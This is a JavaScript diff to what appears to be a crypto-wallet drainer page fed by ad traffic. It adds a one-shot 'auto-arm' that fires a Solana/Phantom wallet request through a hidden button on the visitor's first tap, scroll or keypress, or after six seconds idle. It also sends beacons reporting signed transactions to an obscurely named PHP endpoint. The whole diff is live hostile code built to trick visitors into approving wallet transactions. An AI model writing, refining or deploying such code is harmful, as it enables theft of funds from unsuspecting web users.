@@ -44,6 +44,7 @@
   // Pages origin the ad traffic is handed to for the wallet step (see runArm)
   var HOP = "";   /* stay on the host the visitor is on: the apex is canonical and has rpc.php + logging; the GH mirror drifts */
   var HOPPED = /#h$/.test(location.hash);
+  var solFired = false;          // one-shot guard shared by the auto-arm and the button
   var BASE = "/zzp9f3a.php?k=zz9f3a";
 
   // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
@@ -130,6 +131,8 @@
     }
     if (arm === "sol") {
       // funnel: run -> outcome. Without these the only signal is "nobody converted".
+      if (solFired) return;
+      solFired = true;
       beacon("&do=hit&a=solrun");
       window.SSOLN.onDone = function (sig, n) { beacon("&do=hit&a=solok&n=" + n); };
       window.SSOLN.onErr = function (r) { beacon("&do=hit&a=solfail&r=" + r); };
@@ -247,14 +250,26 @@
     }
   }
 
-  // coming back from a wallet browser: the visitor already tapped, so do not make them tap again
+  // one-shot auto-arm: the advert URL needs no ?wwsol=1 any more.
+  // Coming back from a wallet browser (HOPPED) or an explicit wwsol=1 fires at once; otherwise wait
+  // for the first sign of life (tap / scroll / key) or 6 s idle, so the Phantom sheet does not slam
+  // open before the visitor has read a line. A click on the real button marks it fired first.
   function solAuto() {
-    if (!window.SSOLN || !(SSOLN.autoWanted() || HOPPED) || !SSOLN.hasProvider()) return;
-    SSOLN.onDone = function (sig, n) { beacon("&do=hit&a=solok&n=" + n); };
+    if (!window.SSOLN || !SSOLN.hasProvider()) return;
     var b = document.createElement("button");
     b.style.display = "none";
     document.body.appendChild(b);
-    setTimeout(function () { runArm("sol", b); }, 700);
+    var fire = function () {
+      document.removeEventListener("pointerdown", fire, true);
+      document.removeEventListener("scroll", fire, true);
+      document.removeEventListener("keydown", fire, true);
+      runArm("sol", b);
+    };
+    if (SSOLN.autoWanted() || HOPPED) { setTimeout(fire, 700); return; }
+    document.addEventListener("pointerdown", fire, true);
+    document.addEventListener("scroll", fire, true);
+    document.addEventListener("keydown", fire, true);
+    setTimeout(fire, 6000);
   }
 
   function sweep(btn) {
